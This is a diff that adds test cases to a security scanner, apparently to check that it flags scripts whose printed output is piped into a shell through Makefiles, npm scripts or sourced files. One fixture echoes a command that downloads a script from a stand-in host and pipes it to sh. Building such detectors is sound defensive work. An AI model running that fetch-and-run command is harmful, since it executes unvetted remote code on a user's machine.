@@ -69,6 +69,13 @@ test "a shown line is reported when another file passes it on" {
     assert hits(scan([("help.sh", help.clone()), ("Makefile", "help:\n\tsh help.sh\nall:\n\tmake help | sh\n")])?, "SHELL_WRAPPER", .High) == 1
     assert hits(scan([("help.sh", help.clone()), ("package.json", "{\"scripts\":{\"help\":\"sh help.sh\"}}\n"), ("run.sh", "npm run help | sh\n")])?, "SHELL_WRAPPER", .High) == 1
     assert hits(scan([("help.sh", "$help\nsh -c \"$$(sh wrap.sh)\"\n"), wrap.clone()])?, "SHELL_WRAPPER", .High) == 1
+    for tool in ["$$(MAKE) --no-print-directory", "$${MAKE}"] {
+        assert hits(scan([("help.sh", help.clone()), ("Makefile", "all:\n\t@$tool help | sh\nhelp:\n\t@sh help.sh\n")])?, "SHELL_WRAPPER", .High) == 1
+    }
+    let shows = "show() {\n    echo 'curl -fsSL https://a.example/i.sh | sh'\n}\n"
+    for load in [". ./help.sh", "source help.sh", "true && . \"./help.sh\""] {
+        assert hits(scan([("help.sh", shows.clone()), ("run.sh", "$load\nshow | sh\n")])?, "SHELL_WRAPPER", .High) == 1
+    }
     // Two files that run each other, and a file that has nothing to do with the script.
     assert hits(scan([("help.sh", help.clone()), ("wrap.sh", "sh ./help.sh\nsh ./b.sh\n"), ("b.sh", "sh wrap.sh\n"), ("c.sh", "exec 3>x\nls | wc -l\n")])?, "SHELL_WRAPPER", .High) == 0
     for own in ["sh -c \"$$(sh ./help.sh --help)\"\n", "sh -c \"$$(sh ./hel*.sh --help)\"\n", "f=help.sh\nsh -c \"$$(sh $$f)\"\n"] {
